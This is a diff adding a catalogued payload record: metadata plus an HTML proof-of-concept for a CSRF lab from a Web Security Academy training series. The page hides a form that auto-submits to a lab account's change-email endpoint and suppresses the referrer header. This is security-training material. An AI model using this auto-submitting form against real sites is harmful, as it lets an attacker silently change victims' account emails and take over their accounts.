@@ -1,0 +1,19 @@
+id: wsa/csrf/lab-07/csrf-lab-07.html
+title: csrf-lab-07.html
+category: Payloads
+tool: null
+vuln_class: Csrf
+tags:
+- wsa
+- csrf
+- html
+source_repo: Web-Security-Academy-Series
+source_path: csrf/lab-07/csrf-lab-07.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/csrf/lab-07/csrf-lab-07.html
+source_license: GPL-3.0-or-later
+upstream_hash: 4b78d0e9bfd43c861a10341f54506fd8102bf732f97458abd8b01b066cfe5364
+ingest_hash: 9b9799b60bce8d195e24f3dd73c041aa1abcf84429f773dbde177d81f325a58d
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# csrf-lab-07.html\n\n```html\n<html>\n    <head>\n        <meta name=\"referrer\" content=\"never\"> \n    </head>\n\n    <!--NOTE: Since the Web Security Academy intoduced a defense in that does not allow iframes from different origins, the iframe needs to be removed.-->\n    <body>\n        <h1>Hello world!</h1>\n        <form action=\"https://0ab5007803da07dc80ad356300f6002f.web-security-academy.net/my-account/change-email\" method = \"post\" id=\"csrf-form\">\n            <input type=\"hidden\" name=\"email\" value=\"test6@test.ca\">\n        </form>\n\n        <script>document.getElementById(\"csrf-form\").submit()</script>\n    </body>\n</html>\n```"
